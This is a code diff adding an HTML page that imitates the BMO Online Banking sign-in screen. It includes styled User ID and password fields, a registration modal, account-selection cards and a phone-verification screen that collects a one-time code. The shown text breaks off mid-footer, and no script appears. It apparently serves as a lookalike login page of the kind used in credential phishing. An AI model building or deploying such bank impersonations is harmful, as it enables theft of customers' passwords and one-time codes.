@@ -1,0 +1,3107 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>BMO Online Banking – Sign In</title>
+    <style>
+      *, *::before, *::after { box-sizing: border-box; }
+      html { font-size: 16px; }
+      body {
+        margin: 0;
+        font-family: Arial, Helvetica, "Helvetica Neue", sans-serif;
+        background: #0054a6;
+        min-height: 100vh;
+        display: flex;
+        flex-direction: column;
+      }
+      a { text-decoration: none; color: inherit; }
+      button { font-family: inherit; cursor: pointer; }
+      input { font-family: inherit; }
+
+      /* ── HEADER ── */
+      .login-header {
+        background: #0054a6;
+        padding: 1rem 1.5rem 1.25rem;
+        display: flex;
+        align-items: center;
+        position: relative;
+      }
+      .login-header__logo {
+        display: flex;
+        align-items: center;
+        gap: 0.5rem;
+      }
+      .login-header__logo-img {
+        height: 34px;
+        width: auto;
+        display: block;
+        /* blue SVG → white on blue header */
+        filter: brightness(0) invert(1);
+      }
+
+      /* ── HERO AREA ── */
+      .login-hero {
+        background: #0054a6;
+        padding: 0 1.5rem 2.5rem;
+        position: relative;
+        overflow: hidden;
+      }
+      .login-hero::before {
+        content: '';
+        position: absolute;
+        top: -60px;
+        right: -60px;
+        width: 300px;
+        height: 300px;
+        border-radius: 50%;
+        background: rgba(255,255,255,0.06);
+        pointer-events: none;
+      }
+      .login-hero::after {
+        content: '';
+        position: absolute;
+        top: 40px;
+        right: 40px;
+        width: 180px;
+        height: 180px;
+        border-radius: 50%;
+        background: rgba(255,255,255,0.04);
+        pointer-events: none;
+      }
+      .login-fdic {
+        display: flex;
+        align-items: center;
+        gap: 0.75rem;
+        margin-bottom: 1.25rem;
+        position: relative;
+        z-index: 1;
+      }
+      .login-fdic__badge {
+        font-size: 0.8rem;
+        font-weight: 700;
+        color: white;
+        background: rgba(255,255,255,0.15);
+        border: 1.5px solid rgba(255,255,255,0.35);
+        padding: 0.15rem 0.5rem;
+        border-radius: 3px;
+        letter-spacing: 0.02em;
+        flex-shrink: 0;
+      }
+      .login-fdic__text {
+        font-size: 0.75rem;
+        color: rgba(255,255,255,0.82);
+        line-height: 1.4;
+      }
+      .login-hero__title {
+        font-size: 1.85rem;
+        font-weight: 300;
+        color: white;
+        line-height: 1.25;
+        margin: 0;
+        position: relative;
+        z-index: 1;
+      }
+      .login-hero__title strong {
+        font-weight: 700;
+      }
+
+      /* ── LOGIN CARD ── */
+      .login-card {
+        background: white;
+        border-radius: 16px 16px 0 0;
+        flex: 1;
+        padding: 2rem 1.5rem 1.5rem;
+        position: relative;
+        z-index: 2;
+      }
+
+      /* ── FORM ── */
+      .form-field {
+        margin-bottom: 1.75rem;
+        position: relative;
+      }
+      .form-field__label {
+        display: block;
+        font-size: 0.9375rem;
+        color: #0054a6;
+        font-weight: 400;
+        margin-bottom: 0.35rem;
+      }
+      .form-field__input-wrap {
+        position: relative;
+        display: flex;
+        align-items: center;
+      }
+      .form-field__input {
+        width: 100%;
+        border: none;
+        border-bottom: 1.5px solid #aab4c5;
+        border-radius: 0;
+        padding: 0.5rem 0;
+        font-size: 0.9375rem;
+        color: #1a1f2e;
+        background: transparent;
+        outline: none;
+        transition: border-color 0.2s;
+      }
+      .form-field__input:focus {
+        border-bottom-color: #0054a6;
+      }
+      .form-field__show-btn {
+        position: absolute;
+        right: 0;
+        top: 50%;
+        transform: translateY(-50%);
+        background: none;
+        border: none;
+        font-size: 0.8125rem;
+        font-weight: 700;
+        color: #1a1f2e;
+        letter-spacing: 0.03em;
+        padding: 0.25rem 0;
+        cursor: pointer;
+      }
+      .form-field__forgot {
+        display: block;
+        text-align: right;
+        margin-top: 0.5rem;
+        font-size: 0.75rem;
+        font-weight: 700;
+        color: #0054a6;
+        letter-spacing: 0.03em;
+        text-transform: uppercase;
+        text-decoration: underline dotted;
+        text-underline-offset: 3px;
+      }
+      .form-field__forgot:hover {
+        color: #003b74;
+      }
+
+      /* Remember me */
+      .remember-me {
+        display: flex;
+        align-items: center;
+        justify-content: flex-end;
+        gap: 0.6rem;
+        margin-bottom: 2rem;
+      }
+      .remember-me__checkbox {
+        width: 20px;
+        height: 20px;
+        border: 2px solid #888;
+        border-radius: 3px;
+        appearance: none;
+        -webkit-appearance: none;
+        background: white;
+        cursor: pointer;
+        flex-shrink: 0;
+        position: relative;
+        transition: border-color 0.2s, background 0.2s;
+      }
+      .remember-me__checkbox:checked {
+        background: #0054a6;
+        border-color: #0054a6;
+      }
+      .remember-me__checkbox:checked::after {
+        content: '';
+        position: absolute;
+        left: 4px;
+        top: 1px;
+        width: 8px;
+        height: 12px;
+        border: 2.5px solid white;
+        border-top: none;
+        border-left: none;
+        transform: rotate(42deg);
+      }
+      .remember-me__label {
+        font-size: 0.9375rem;
+        color: #1a1f2e;
+        cursor: pointer;
+      }
+
+      /* Buttons */
+      .btn-signin-main {
+        display: block;
+        width: 100%;
+        background: #004c94;
+        color: white;
+        border: none;
+        border-radius: 9999px;
+        padding: 1rem;
+        font-size: 0.9375rem;
+        font-weight: 700;
+        letter-spacing: 0.07em;
+        text-transform: uppercase;
+        text-align: center;
+        margin-bottom: 1rem;
+        cursor: pointer;
+        transition: background 0.18s;
+      }
+      .btn-signin-main:hover {
+        background: #003b74;
+      }
+      .btn-register {
+        display: block;
+        width: 100%;
+        background: transparent;
+        color: #0054a6;
+        border: 2px solid #0054a6;
+        border-radius: 9999px;
+        padding: 0.95rem;
+        font-size: 0.9375rem;
+        font-weight: 700;
+        letter-spacing: 0.07em;
+        text-transform: uppercase;
+        text-align: center;
+        margin-bottom: 2rem;
+        cursor: pointer;
+        transition: background 0.18s, color 0.18s;
+      }
+      .btn-register:hover {
+        background: #0054a6;
+        color: white;
+      }
+
+      /* Quick actions */
+      .quick-actions {
+        display: flex;
+        justify-content: space-around;
+        gap: 0.5rem;
+        padding: 1.5rem 0 1rem;
+        border-top: 1px solid #e5eaf3;
+      }
+      .quick-action {
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        gap: 0.5rem;
+        color: #0054a6;
+        font-size: 0.6875rem;
+        font-weight: 700;
+        letter-spacing: 0.05em;
+        text-transform: uppercase;
+        text-align: center;
+        cursor: pointer;
+        border: none;
+        background: none;
+        transition: opacity 0.18s;
+      }
+      .quick-action:hover {
+        opacity: 0.75;
+      }
+      .quick-action__icon {
+        width: 48px;
+        height: 48px;
+        border-radius: 50%;
+        background: #0054a6;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        flex-shrink: 0;
+      }
+      .quick-action__icon svg {
+        color: white;
+      }
+
+      /* ── FOOTER LEGAL ── */
+      .login-footer {
+        background: white;
+        padding: 0 1.5rem 2rem;
+      }
+      .login-footer__divider {
+        border: none;
+        border-top: 1px solid #d0d9e8;
+        margin: 0 0 1rem;
+      }
+      .login-footer__legal-row {
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        margin-bottom: 1.25rem;
+      }
+      .login-footer__legal-link {
+        font-size: 0.8125rem;
+        font-weight: 700;
+        color: #1a1f2e;
+      }
+      .login-footer__version {
+        font-size: 0.75rem;
+        color: #6b7a94;
+      }
+      .login-footer__badges {
+        display: flex;
+        align-items: center;
+        gap: 1.5rem;
+      }
+      .login-footer__fdic-badge {
+        display: flex;
+        flex-direction: column;
+        border-right: 1px solid #d0d9e8;
+        padding-right: 1.5rem;
+      }
+      .login-footer__fdic-member {
+        font-size: 0.65rem;
+        font-weight: 700;
+        color: #1a1f2e;
+        letter-spacing: 0.02em;
+        margin-bottom: 1px;
+      }
+      .login-footer__fdic-text {
+        font-size: 1.375rem;
+        font-weight: 900;
+        color: #1a1f2e;
+        letter-spacing: -0.01em;
+        line-height: 1;
+      }
+      .login-footer__nmls {
+        display: flex;
+        align-items: center;
+        gap: 0.6rem;
+      }
+      .login-footer__housing-icon {
+        width: 40px;
+        height: 44px;
+      }
+      .login-footer__nmls-text {
+        font-size: 0.875rem;
+        font-weight: 700;
+        color: #0054a6;
+        letter-spacing: 0.01em;
+      }
+
+      /* ── ACCOUNT SELECTION CARDS ── */
+      .acct-card {
+        display: flex;
+        align-items: flex-start;
+        gap: 0.85rem;
+        border: 2px solid #d0d9e8;
+        border-radius: 12px;
+        padding: 1rem 1rem 1rem 0.85rem;
+        margin-bottom: 0.9rem;
+        cursor: pointer;
+        transition: border-color 0.2s, box-shadow 0.2s;
+        position: relative;
+        background: white;
+      }
+      .acct-card:hover { border-color: #0054a6; }
+      .acct-radio {
+        position: absolute;
+        opacity: 0;
+        pointer-events: none;
+      }
+      .acct-radio:checked ~ .acct-card__check { opacity: 1; }
+      .acct-card:has(.acct-radio:checked) {
+        border-color: #0054a6;
+        box-shadow: 0 0 0 2px rgba(0,84,166,0.12);
+        background: #f0f6ff;
+      }
+      .acct-card__icon {
+        flex-shrink: 0;
+        width: 40px;
+        height: 40px;
+        border-radius: 50%;
+        background: #e8f0fb;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        color: #0054a6;
+        margin-top: 0.1rem;
+      }
+      .acct-card:has(.acct-radio:checked) .acct-card__icon {
+        background: #0054a6;
+        color: white;
+      }
+      .acct-card__body {
+        flex: 1;
+        display: flex;
+        flex-direction: column;
+        gap: 0.3rem;
+      }
+      .acct-card__name {
+        font-size: 0.9375rem;
+        font-weight: 700;
+        color: #1a1f2e;
+      }
+      .acct-card__desc {
+        font-size: 0.8rem;
+        color: #6b7a94;
+        line-height: 1.45;
+      }
+      .acct-card__check {
+        flex-shrink: 0;
+        width: 22px;
+        height: 22px;
+        border-radius: 50%;
+        background: #0054a6;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        opacity: 0;
+        transition: opacity 0.2s;
+        margin-top: 0.15rem;
+      }
+      /* Account info box in success screen */
+      .acct-info-box {
+        background: #f0f6ff;
+        border: 1.5px solid #b8d0f0;
+        border-radius: 10px;
+        padding: 0.9rem 1rem;
+        margin: 0.6rem 0 0.5rem;
+        text-align: left;
+      }
+      .acct-info-box__title {
+        font-size: 0.75rem;
+        font-weight: 700;
+        letter-spacing: 0.06em;
+        text-transform: uppercase;
+        color: #0054a6;
+        margin-bottom: 0.45rem;
+      }
+      .acct-info-row {
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        font-size: 0.8125rem;
+        color: #1a1f2e;
+        padding: 0.25rem 0;
+        border-bottom: 1px solid #d0e3f8;
+      }
+      .acct-info-row:last-child { border-bottom: none; }
+      .acct-info-row__label { color: #6b7a94; font-size: 0.75rem; }
+      .acct-info-row__value { font-weight: 700; letter-spacing: 0.04em; }
+      /* ── REGISTER MODAL ── */
+      .reg-overlay {
+        display: none;
+        position: fixed;
+        inset: 0;
+        background: rgba(0,0,0,0.55);
+        z-index: 9999;
+        align-items: flex-end;
+        justify-content: center;
+      }
+      .reg-overlay.visible {
+        display: flex;
+      }
+      .reg-modal {
+        background: white;
+        border-radius: 20px 20px 0 0;
+        width: 100%;
+        max-width: 560px;
+        max-height: 92vh;
+        overflow-y: auto;
+        padding: 2rem 1.5rem 2.5rem;
+        animation: slideUp 0.3s ease;
+      }
+      @keyframes slideUp {
+        from { transform: translateY(60px); opacity: 0; }
+        to   { transform: translateY(0);   opacity: 1; }
+      }
+      @keyframes verifyShake {
+        0%,100% { transform: translateX(0); }
+        20%      { transform: translateX(-6px); }
+        40%      { transform: translateX(6px); }
+        60%      { transform: translateX(-4px); }
+        80%      { transform: translateX(4px); }
+      }
+      .reg-modal__header {
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        margin-bottom: 0.5rem;
+      }
+      .reg-modal__title {
+        font-size: 1.35rem;
+        font-weight: 700;
+        color: #0054a6;
+        margin: 0;
+      }
+      .reg-modal__close {
+        background: none;
+        border: none;
+        cursor: pointer;
+        color: #6b7a94;
+        padding: 0.25rem;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        transition: color 0.18s;
+      }
+      .reg-modal__close:hover { color: #1a1f2e; }
+      /* Steps indicator */
+      .reg-steps {
+        display: flex;
+        align-items: center;
+        margin-bottom: 1.75rem;
+        gap: 0;
+      }
+      .reg-step {
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        flex: 1;
+        position: relative;
+      }
+      .reg-step__circle {
+        width: 30px;
+        height: 30px;
+        border-radius: 50%;
+        background: #e5eaf3;
+        color: #6b7a94;
+        font-size: 0.8125rem;
+        font-weight: 700;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        margin-bottom: 0.3rem;
+        transition: background 0.25s, color 0.25s;
+        position: relative;
+        z-index: 1;
+      }
+      .reg-step.active .reg-step__circle,
+      .reg-step.done .reg-step__circle {
+        background: #0054a6;
+        color: white;
+      }
+      .reg-step__label {
+        font-size: 0.65rem;
+        font-weight: 700;
+        letter-spacing: 0.04em;
+        text-transform: uppercase;
+        color: #6b7a94;
+        text-align: center;
+      }
+      .reg-step.active .reg-step__label,
+      .reg-step.done .reg-step__label { color: #0054a6; }
+      .reg-step:not(:last-child)::after {
+        content: '';
+        position: absolute;
+        top: 15px;
+        left: calc(50% + 15px);
+        right: calc(-50% + 15px);
+        height: 2px;
+        background: #e5eaf3;
+        z-index: 0;
+      }
+      .reg-step.done:not(:last-child)::after { background: #0054a6; }
+      /* Panel */
+      .reg-panel { display: none; }
+      .reg-panel.active { display: block; }
+      /* Fields inside modal reuse .form-field styles */
+      .reg-row {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 0 1.25rem;
+      }
+      .reg-hint {
+        font-size: 0.75rem;
+        color: #6b7a94;
+        margin-top: 0.3rem;
+      }
+      .reg-error {
+        font-size: 0.75rem;
+        color: #b91c1c;
+        margin-top: 0.3rem;
+        display: none;
+      }
+      .reg-error.visible { display: block; }
+      /* Nav buttons */
+      .reg-nav {
+        display: flex;
+        gap: 0.75rem;
+        margin-top: 1.75rem;
+      }
+      .reg-nav .btn-back {
+        flex: 1;
+        background: transparent;
+        border: 2px solid #0054a6;
+        color: #0054a6;
+        border-radius: 9999px;
+        padding: 0.85rem;
+        font-size: 0.875rem;
+        font-weight: 700;
+        letter-spacing: 0.06em;
+        text-transform: uppercase;
+        cursor: pointer;
+        transition: background 0.18s, color 0.18s;
+      }
+      .reg-nav .btn-back:hover { background: #0054a6; color: white; }
+      .reg-nav .btn-next {
+        flex: 2;
+        background: #0054a6;
+        border: none;
+        color: white;
+        border-radius: 9999px;
+        padding: 0.85rem;
+        font-size: 0.875rem;
+        font-weight: 700;
+        letter-spacing: 0.06em;
+        text-transform: uppercase;
+        cursor: pointer;
+        transition: background 0.18s;
+      }
+      .reg-nav .btn-next:hover { background: #003b74; }
+      /* Success state */
+      .reg-success {
+        text-align: center;
+        padding: 1.5rem 0 0.5rem;
+      }
+      .reg-success__icon {
+        width: 64px;
+        height: 64px;
+        border-radius: 50%;
+        background: #0054a6;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        margin: 0 auto 1.25rem;
+      }
+      .reg-success__title {
+        font-size: 1.25rem;
+        font-weight: 700;
+        color: #0054a6;
+        margin: 0 0 0.5rem;
+      }
+      .reg-success__sub {
+        font-size: 0.9375rem;
+        color: #4a5568;
+        margin: 0 0 0.5rem;
+      }
+      .reg-success__uid {
+        font-size: 1.1rem;
+        font-weight: 700;
+        color: #1a1f2e;
+        background: #f0f4fa;
+        border-radius: 8px;
+        padding: 0.5rem 1rem;
+        display: inline-block;
+        margin: 0.25rem 0 1.5rem;
+        letter-spacing: 0.08em;
+      }
+      .reg-modal__subtitle {
+        font-size: 0.875rem;
+        color: #6b7a94;
+        margin: 0 0 1.5rem;
+      }
+
+      @media (min-width: 640px) {
+        .reg-modal {
+          border-radius: 16px;
+          margin: auto;
+          max-height: 88vh;
+        }
+        .reg-overlay { align-items: center; }
+      }
+
+      /* ── PHONE VERIFY — FULL PAGE SCREEN ── */
+      .verify-screen {
+        display: none;
+        position: fixed;
+        inset: 0;
+        z-index: 9999;
+        flex-direction: column;
+        background: #0072c6;
+        overflow-y: auto;
+      }
+      .verify-screen.visible {
+        display: flex;
+      }
+      /* Blue hero section */
+      .verify-hero {
+        background: #0072c6;
+        padding: 1.25rem 1.5rem 2rem;
+        position: relative;
+        overflow: hidden;
+        flex-shrink: 0;
+      }
+      .verify-hero::before {
+        content: '';
+        position: absolute;
+        top: -40px;
+        right: -60px;
+        width: 260px;
+        height: 260px;
+        border-radius: 50%;
+        background: rgba(255,255,255,0.07);
+        pointer-events: none;
+      }
+      .verify-hero::after {
+        content: '';
+        position: absolute;
+        top: 60px;
+        right: 30px;
+        width: 160px;
+        height: 160px;
+        border-radius: 50%;
+        background: rgba(255,255,255,0.05);
+        pointer-events: none;
+      }
+      .verify-hero__logo-row {
+        display: flex;
+        align-items: center;
+        gap: 0.6rem;
+        margin-bottom: 0.9rem;
+        position: relative;
+        z-index: 1;
+      }
+      .verify-hero__logo-img {
+        height: 30px;
+        width: auto;
+        filter: brightness(0) invert(1);
+      }
+      .verify-hero__bmo-badge {
+        width: 36px;
+        height: 36px;
+        border-radius: 50%;
+        background: #e03a3a;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        flex-shrink: 0;
+      }
+      .verify-hero__fdic-row {
+        display: flex;
+        align-items: flex-start;
+        gap: 0.65rem;
+        margin-bottom: 1.1rem;
+        position: relative;
+        z-index: 1;
+      }
+      .verify-hero__fdic-badge {
+        font-size: 0.9rem;
+        font-weight: 900;
+        color: white;
+        background: rgba(255,255,255,0.18);
+        border: 1.5px solid rgba(255,255,255,0.4);
+        padding: 0.1rem 0.45rem;
+        border-radius: 3px;
+        flex-shrink: 0;
+        letter-spacing: 0.01em;
+        margin-top: 1px;
+      }
+      .verify-hero__fdic-text {
+        font-size: 0.72rem;
+        color: rgba(255,255,255,0.85);
+        line-height: 1.45;
+        font-style: italic;
+      }
+      .verify-hero__title {
+        font-size: 1.9rem;
+        font-weight: 300;
+        color: white;
+        line-height: 1.2;
+        margin: 0;
+        position: relative;
+        z-index: 1;
+      }
+      .verify-hero__title strong {
+        font-weight: 700;
+      }
+      /* White card panel */
+      .verify-card {
+        background: white;
+        border-radius: 16px 16px 0 0;
+        flex: 1;
+        padding: 2rem 1.5rem 3rem;
+        text-align: center;
+      }
+      /* Identity illustration */
+      .verify-illustration {
+        width: 100px;
+        height: 100px;
+        margin: 0 auto 1.25rem;
+      }
+      .verify-sent-title {
+        font-size: 1.1rem;
+        font-weight: 700;
+        color: #1a1f2e;
+        margin: 0 0 0.5rem;
+      }
+      .verify-sent-body {
+        font-size: 1rem;
+        color: #1a1f2e;
+        margin: 0 0 0.25rem;
+        line-height: 1.5;
+      }
+      .verify-sent-note {
+        font-size: 1rem;
+        color: #1a1f2e;
+        margin: 0 0 1.5rem;
+        line-height: 1.5;
+      }
+      /* Wide single code input */
+      .verify-code-input-wrap {
+        border: 1.5px solid #aab4c5;
+        border-radius: 6px;
+        padding: 0;
+        margin: 0 0 1.5rem;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        height: 64px;
+        position: relative;
+      }
+      .verify-code-input-wrap:focus-within {
+        border-color: #0054a6;
+        box-shadow: 0 0 0 3px rgba(0,84,166,0.1);
+      }
+      .verify-code-single {
+        width: 100%;
+        height: 100%;
+        border: none;
+        outline: none;
+        font-size: 1.6rem;
+        font-weight: 700;
+        letter-spacing: 0.22em;
+        text-align: center;
+        color: #1a1f2e;
+        background: transparent;
+        padding: 0 1rem;
+      }
+      /* Trust this device row */
+      .verify-trust-row {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 0.6rem;
+        margin-bottom: 1.75rem;
+      }
+      .verify-trust-label {
+        font-size: 1rem;
+        color: #1a1f2e;
+      }
+      .verify-trust-info {
+        width: 22px;
+        height: 22px;
+        border-radius: 50%;
+        border: 2px solid #0054a6;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        color: #0054a6;
+        font-size: 0.75rem;
+        font-weight: 700;
+        flex-shrink: 0;
+        cursor: pointer;
+      }
+      /* Toggle switch */
+      .verify-toggle {
+        position: relative;
+        width: 52px;
+        height: 28px;
+        flex-shrink: 0;
+      }
+      .verify-toggle input {
+        opacity: 0;
+        width: 0;
+        height: 0;
+        position: absolute;
+      }
+      .verify-toggle__track {
+        position: absolute;
+        inset: 0;
+        border-radius: 9999px;
+        background: #aab4c5;
+        transition: background 0.2s;
+        cursor: pointer;
+      }
+      .verify-toggle input:checked + .verify-toggle__track {
+        background: #0054a6;
+      }
+      .verify-toggle__thumb {
+        position: absolute;
+        top: 3px;
+        left: 3px;
+        width: 22px;
+        height: 22px;
+        border-radius: 50%;
+        background: white;
+        box-shadow: 0 1px 3px rgba(0,0,0,0.25);
+        transition: transform 0.2s;
+        pointer-events: none;
+      }
+      .verify-toggle input:checked ~ .verify-toggle__thumb {
+        transform: translateX(24px);
+      }
+      /* Didn't get code section */
+      .verify-no-code {
+        font-size: 1rem;
+        color: #1a1f2e;
+        margin-bottom: 1rem;
+      }
+      .verify-bottom-actions {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 0.5rem;
+      }
+      .verify-link-btn {
+        background: none;
+        border: none;
+        font-size: 0.8125rem;
+        font-weight: 700;
+        letter-spacing: 0.06em;
+        text-transform: uppercase;
+        color: #0054a6;
+        cursor: pointer;
+        text-decoration: underline dotted;
+        text-underline-offset: 3px;
+        padding: 0.35rem 0.1rem;
+        transition: color 0.18s;
+      }
+      .verify-link-btn:disabled {
+        color: #aab4c5;
+        text-decoration: none;
+        cursor: default;
+      }
+      .verify-link-btn:not(:disabled):hover { color: #003b74; }
+      .verify-or-sep {
+        font-size: 0.875rem;
+        color: #4a5568;
+      }
+      .verify-error {
+        font-size: 0.8125rem;
+        color: #b91c1c;
+        margin-bottom: 0.75rem;
+        min-height: 1.1em;
+      }
+      .verify-timer {
+        font-size: 0.8125rem;
+        color: #6b7a94;
+        margin-bottom: 0.75rem;
+      }
+      .verify-timer span { font-weight: 700; color: #b91c1c; }
+      .verify-demo-note {
+        background: #fff3cd;
+        border: 1px solid #ffc107;
+        border-radius: 6px;
+        padding: 0.55rem 0.9rem;
+        font-size: 0.82rem;
+        color: #856404;
+        margin-bottom: 1rem;
+        font-weight: 600;
+        letter-spacing: 0.04em;
+      }
+      @keyframes verifyShake {
+        0%,100% { transform: translateX(0); }
+        20%      { transform: translateX(-6px); }
+        40%      { transform: translateX(6px); }
+        60%      { transform: translateX(-4px); }
+        80%      { transform: translateX(4px); }
+      }
+
+      /* ── TOAST / ERROR MESSAGE ── */
+      .login-toast {
+        display: none;
+        background: #fde8e8;
+        border: 1px solid #f5c6c6;
+        border-radius: 8px;
+        padding: 0.75rem 1rem;
+        margin-bottom: 1.25rem;
+        font-size: 0.875rem;
+        color: #b91c1c;
+        line-height: 1.4;
+      }
+      .login-toast.visible {
+        display: block;
+      }
+
+      /* ── BACK LINK ── */
+      .back-link {
+        display: inline-flex;
+        align-items: center;
+        gap: 0.35rem;
+        font-size: 0.8125rem;
+        color: rgba(255,255,255,0.85);
+        font-weight: 500;
+        margin-bottom: 0.75rem;
+        transition: color 0.18s;
+        position: relative;
+        z-index: 1;
+      }
+      .back-link:hover { color: white; }
+
+      @media (min-width: 480px) {
+        .login-hero__title { font-size: 2.2rem; }
+        .login-card { border-radius: 20px 20px 0 0; }
+      }
+      @media (min-width: 640px) {
+        body { background: #f0f4fa; }
+        .login-header {
+          background: white;
+          border-bottom: 1px solid #d0d9e8;
+          padding: 0.9rem 2rem;
+        }
+        /* On white header, restore original blue color — remove white filter */
+        .login-header__logo-img {
+          filter: none;
+        }
+        .login-hero {
+          padding: 2rem 2rem 3rem;
+          background: linear-gradient(135deg, #003b74 0%, #0054a6 60%, #1a6dd4 100%);
+        }
+        .login-card {
+          max-width: 480px;
+          margin: 0 auto;
+          border-radius: 16px;
+          box-shadow: 0 8px 32px rgba(0,0,0,0.14);
+          padding: 2.5rem 2rem;
+        }
+        .login-footer {
+          max-width: 480px;
+          margin: 0 auto;
+          background: transparent;
+        }
+        .login-footer__divider { border-top-color: #b8cde5; }
+        .login-footer__legal-link { color: #1a1f2e; }
+        .login-footer__version { color: #4a5568; }
+      }
+    </style>
+  </head>
+  <body>
+    <!-- HEADER -->
+    <header class="login-header">
+      <a href="index.html" class="login-header__logo" aria-label="BMO Home">
+        <img
+          src="https://c.animaapp.com/mpcpo4m9UEohIQ/img/bmo-blue-on-transparent-en_3.svg"
+          alt="BMO"
+          class="login-header__logo-img"
+          width="120"
+          height="34"
+          onerror="this.style.display='none';this.nextElementSibling.style.display='block';"
+        /><span
+          style="display:none;font-size:1.6rem;font-weight:700;letter-spacing:-0.02em;color:white;"
+          >BMO</span
+        >
+      </a>
+    </header>
+
+    <!-- HERO -->
+    <div class="login-hero">
+      <a href="index.html" class="back-link" aria-label="Back to home">
+        <svg
+          width="16"
+          height="16"
+          viewBox="0 0 24 24"
+          fill="none"
+          stroke="currentColor"
+          stroke-width="2.5"
+          stroke-linecap="round"
+          stroke-linejoin="round"
+          aria-hidden="true"
+        >
+          <path d="M19 12H5M12 5l-7 7 7 7" />
+        </svg>
+        Back
+      </a>
+      <div class="login-fdic">
+        <span class="login-fdic__badge">FDIC</span>
+        <span class="login-fdic__text"
+          >FDIC-Insured &ndash; Backed by the full faith and credit of the U.S.
+          Government</span
+        >
+      </div>
+      <h1 class="login-hero__title">
+        Discover the benefits of banking <strong>online.</strong>
+      </h1>
+    </div>
+
+    <!-- LOGIN CARD -->
+    <div class="login-card">
+      <div class="login-toast" id="loginToast" role="alert" aria-live="polite">
+        Your User ID or Password is incorrect. Please try again.
+      </div>
+
+      <form id="loginForm" novalidate>
+        <!-- User ID -->
+        <div class="form-field">
+          <label class="form-field__label" for="userId">User ID</label>
+          <div class="form-field__input-wrap">
+            <input
+              type="text"
+              id="userId"
+              name="userId"
+              class="form-field__input"
+              autocomplete="username"
+              spellcheck="false"
+              autocapitalize="none"
+              aria-required="true"
+            />
+          </div>
+          <a href="#" class="form-field__forgot" tabindex="0"
+            >FORGOT USER ID?</a
+          >
+        </div>
+
+        <!-- Password -->
+        <div class="form-field">
+          <label class="form-field__label" for="password">Password</label>
+          <div class="form-field__input-wrap">
+            <input
+              type="password"
+              id="password"
+              name="password"
+              class="form-field__input"
+              style="padding-right: 3.5rem;"
+              autocomplete="current-password"
+              aria-required="true"
+            />
+            <button
+              type="button"
+              class="form-field__show-btn"
+              id="showPwBtn"
+              aria-label="Show password"
+            >
+              SHOW
+            </button>
+          </div>
+          <a href="#" class="form-field__forgot" tabindex="0"
+            >FORGOT PASSWORD?</a
+          >
+        </div>
+
+        <!-- Remember me -->
+        <div class="remember-me">
+          <input
+            type="checkbox"
+            class="remember-me__checkbox"
+            id="rememberMe"
+            name="rememberMe"
+          />
+          <label class="remember-me__label" for="rememberMe">Remember me</label>
+        </div>
+
+        <!-- Sign In -->
+        <button type="submit" class="btn-signin-main">SIGN IN</button>
+      </form>
+
+      <!-- Register -->
+      <button type="button" class="btn-register" id="openRegisterBtn">
+        REGISTER
+      </button>
+
+      <!-- Quick actions -->
+      <div class="quick-actions" role="list">
+        <button
+          class="quick-action"
+          type="button"
+          role="listitem"
+          aria-label="BMO Assist"
+        >
+          <span class="quick-action__icon" aria-hidden="true">
+            <svg
+              width="22"
+              height="22"
+              viewBox="0 0 24 24"
+              fill="none"
+              stroke="currentColor"
+              stroke-width="2"
+              stroke-linecap="round"
+              stroke-linejoin="round"
+              aria-hidden="true"
+            >
+              <path
+                d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"
+              />
+            </svg>
+          </span>
+          BMO ASSIST
+        </button>
+        <button
+          class="quick-action"
+          type="button"
+          role="listitem"
+          aria-label="Contact Us"
+        >
+          <span class="quick-action__icon" aria-hidden="true">
+            <svg
+              width="22"
+              height="22"
+              viewBox="0 0 24 24"
+              fill="none"
+              stroke="currentColor"
+              stroke-width="2"
+              stroke-linecap="round"
+              stroke-linejoin="round"
+              aria-hidden="true"
+            >
+              <path
+                d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07A19.5 19.5 0 0 1 4.69 12 19.79 19.79 0 0 1 1.63 3.4 2 2 0 0 1 3.6 1.22h3a2 2 0 0 1 2 1.72c.127.96.361 1.903.7 2.81a2 2 0 0 1-.45 2.11L7.91 8.9a16 16 0 0 0 6.09 6.09l.95-.96a2 2 0 0 1 2.11-.45c.907.339 1.85.573 2.81.7A2 2 0 0 1 22 16.92z"
+              />
+            </svg>
+          </span>
+          CONTACT US
+        </button>
+        <button
+          class="quick-action"
+          type="button"
+          role="listitem"
+          aria-label="ATM and Branch"
+        >
+          <span class="quick-action__icon" aria-hidden="true">
+            <svg
+              width="22"
+              height="22"
+              viewBox="0 0 24 24"
+              fill="none"
+              stroke="currentColor"
+              stroke-width="2"
+              stroke-linecap="round"
+              stroke-linejoin="round"
+              aria-hidden="true"
+            >
+              <path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z" />
+              <circle cx="12" cy="10" r="3" />
+            </svg>
+          </span>
+          ATM &amp; BRANCH
+        </button>
+      </div>
+    </div>
+    <!-- end .login-card -->
+
+    <!-- FOOTER LEGAL -->
+    <footer class="login-footer">
+      <hr class="login-footer__divider" />
+      <div class="login-footer__legal-row">
+        <a href="#" class="login-footer__legal-link">Legal &amp; privacy</a>
+        <span class="login-footer__version">App version: 26.3.114-2</span>
+      </div>
+      <div class="login-footer__badges">
+        <div class="login-footer__fdic-badge">
+          <span class="login-footer__fdic-member">Member</span>
+          <span class="login-footer__fdic-text">FDIC</span>
+        </div>
+        <div class="login-footer__nmls">
+          <!-- Equal Housing Lender icon (SVG inline) -->
+          <svg
+            class="login-footer__housing-icon"
